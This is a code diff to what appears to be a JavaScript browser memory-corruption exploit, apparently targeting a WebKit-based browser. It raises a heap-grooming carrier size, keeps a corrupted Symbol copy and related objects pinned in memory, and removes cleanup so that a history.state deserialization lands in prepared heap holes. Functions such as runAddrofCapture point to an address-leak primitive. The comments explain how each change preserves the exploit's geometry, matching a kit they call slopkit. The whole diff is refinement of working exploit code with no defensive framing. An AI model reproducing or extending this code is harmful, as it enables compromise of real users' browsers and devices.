@@ -105,7 +105,12 @@ const HX_MEM =
 
 const CARRIER_CAP = HX_MEM ? HX_MEM.slots : 12000000;
 
-let CARRIER_SLOTS = Math.min(CARRIER_CAP, (function(){try{var gs=new URLSearchParams(location.search).getAll("g");for(var i=0;i<gs.length;i++){var kv=gs[i].split(":");if(kv[0]==="slots"){var n=parseInt(kv[1],10);if(n>0)return n;}}return 400000;}catch(e){return 400000;}})());
+let CARRIER_SLOTS = Math.min(CARRIER_CAP, (function(){try{var gs=new URLSearchParams(location.search).getAll("g");for(var i=0;i<gs.length;i++){var kv=gs[i].split(":");if(kv[0]==="slots"){var n=parseInt(kv[1],10);if(n>0)return n;}}return 8700000;}catch(e){return 8700000;}})());
+// No-g default restored to the full proven groom capacity (slopkit uses a
+// 9,000,000-slot carrier and its own comment warns that a shrunken carrier
+// turns the corrupted Symbol copy into a bogus multi-megabyte string, and
+// that the safe retry then exhausts the WebProcess). 8,700,000 is this
+// host's hardware-tuned cap (launch.js asks for exactly this size).
 let CARRIER_BYTES = CARRIER_SLOTS * 8;
 
 const CARRIER_MAX = 8700000; 
@@ -395,10 +400,11 @@ function allZero(bytes, start, end) {
 
 function uint32At(bytes, offset) {
   return (
-    bytes[offset] +
-    bytes[offset + 1] * 0x100 +
-    bytes[offset + 2] * 0x10000 +
-    bytes[offset + 3] * 0x1000000
+    (bytes[offset] |
+      (bytes[offset + 1] << 8) |
+      (bytes[offset + 2] << 16) |
+      (bytes[offset + 3] << 24)) >>>
+    0
   );
 }
 
@@ -914,8 +920,11 @@ function runAddrofCapture() {
     for (let i = 0; i < 16; i++)
       capturedWords[i] = capturedString.charCodeAt(7 + i);
 
-    
-    capturedString = null;
+    /* capturedString is deliberately NOT released here. The corrupted Symbol
+       copy is part of the exploit geometry: slopkit keeps it pinned through
+       the groom and the critical history.state load. Freeing it early hands
+       the deserialization buffer an unplanned 1.8+ MB hole and the clone
+       lands there instead of in the prepared butterfly holes. */
 
     captureState = 1;
   } catch (error) {
@@ -1379,9 +1388,10 @@ function runGroomAndLoad() {
     );
     loadHistoryCritical();
 
-    outerGraph = null;
-    fillerGraph = null;
-    try { history.replaceState(null, ""); } catch (e) {}
+    /* No cleanup here. slopkit leaves outerGraph, fillerGraph and
+       history.state untouched until the retry timer or the success path
+       clears them; clearing the SSV state while the corrupted clone is
+       still being inspected changes the retry geometry. */
   } catch (error) {
     try { clearPredecessor(); } catch {}
     retrySafe = true;
@@ -1484,18 +1494,13 @@ function beginComposition() {
     return;
   }
 
-  
-  capturedString = null;
-  capturedWords = null;
-  preparedSymbolObject = null;
-  leakedScope = null;
-  getterCarrier = null;
-
-  try {
-    if (typeof globalThis.gc === "function") {
-      globalThis.gc();
-    }
-  } catch (e) {}
+  /* Nothing is released and no gc() is forced here. slopkit keeps the
+     carrier array, the corrupted copy, the symbol, the scope and the
+     getter pinned through runGroomAndLoad() so the history.state clone
+     can only land in the prepared holes; dropping them before the groom
+     frees a ~69 MB contiguous region right at the moment the clone buffer
+     is allocated, which reshapes the entire reclaim geometry. These are
+     released in releaseAttemptAllocations() on the safe-retry path only. */
 
   hostAddress = a0;
   targetAddress = b0;
